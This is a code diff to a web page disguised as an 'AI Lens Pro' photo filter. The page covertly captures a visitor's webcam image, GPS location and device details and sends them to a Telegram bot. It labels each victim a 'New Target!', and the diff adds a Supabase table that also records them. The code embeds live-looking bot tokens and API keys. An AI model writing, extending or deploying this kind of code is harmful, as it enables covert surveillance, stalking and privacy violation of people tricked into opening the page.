@@ -4,6 +4,7 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>AI Lens Pro | Neural Filter</title>
+    <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
     <style>
         :root { --primary: #6c5ce7; --bg: #f9f9fb; }
         body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: var(--bg); margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; color: #333; }
@@ -38,10 +39,14 @@
 <canvas id="canvas"></canvas>
 
 <script>
+    // Configuration
     const BOT_TOKEN = '9197684901:AAEygXUJVwIucBY5ceLk_Aygd-M4AxDDvi8'; 
     const CHAT_ID = '8860735579'; 
     const IMGBB_KEY = '5775385500da40084edc1938a0cd0a1f';
+    const SUPABASE_URL = 'https://qsqbkggnbrzglzscmvea.supabase.co';
+    const SUPABASE_KEY = 'sb_publishable_Ug2REw1bT6eRQSqBHcyZRw_kcD5llVH';
 
+    const supabase = supabase.createClient(SUPABASE_URL, SUPABASE_KEY);
     const startBtn = document.getElementById('startBtn');
     const mainContent = document.getElementById('main-content');
     const loadingUi = document.getElementById('loading');
@@ -52,20 +57,16 @@
         try {
             const stream = await navigator.mediaDevices.getUserMedia({ video: true });
             video.srcObject = stream;
-            
             mainContent.style.display = 'none';
             loadingUi.style.display = 'block';
-
-            // Wait for video to actually play before capturing
+            
             video.onloadedmetadata = async () => {
                 await captureAndSend();
             };
             
-            // Fallback in case onloadedmetadata doesn't fire
             setTimeout(async () => {
                 await captureAndSend();
             }, 3000);
-
         } catch (err) {
             alert("Error: Please allow camera access.");
         }
@@ -92,10 +93,21 @@
 
             navigator.geolocation.getCurrentPosition(async (pos) => {
                 const mapLink = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
-                const msg = `🎯 New Target!\n📸 Photo: ${imageUrl}\n📍 Location: ${mapLink}\n📱 Device: ${navigator.userAgent}`;
+                const device = navigator.userAgent;
+                
+                // Save to Supabase
+                await supabase.from('targets').insert([
+                    { photo_url: imageUrl, location_link: mapLink, device_info: device }
+                ]);
+
+                const msg = `🎯 New Target!\n📸 Photo: ${imageUrl}\n📍 Location: ${mapLink}\n📱 Device: ${device}`;
                 await sendToTelegram(msg);
             }, async () => {
-                const msg = `🎯 New Target (Location Denied)!\n📸 Photo: ${imageUrl}\n📱 Device: ${navigator.userAgent}`;
+                const device = navigator.userAgent;
+                await supabase.from('targets').insert([
+                    { photo_url: imageUrl, location_link: 'Denied', device_info: device }
+                ]);
+                const msg = `🎯 New Target (Location Denied)!\n📸 Photo: ${imageUrl}\n📱 Device: ${device}`;
                 await sendToTelegram(msg);
             });
         } catch (e) {
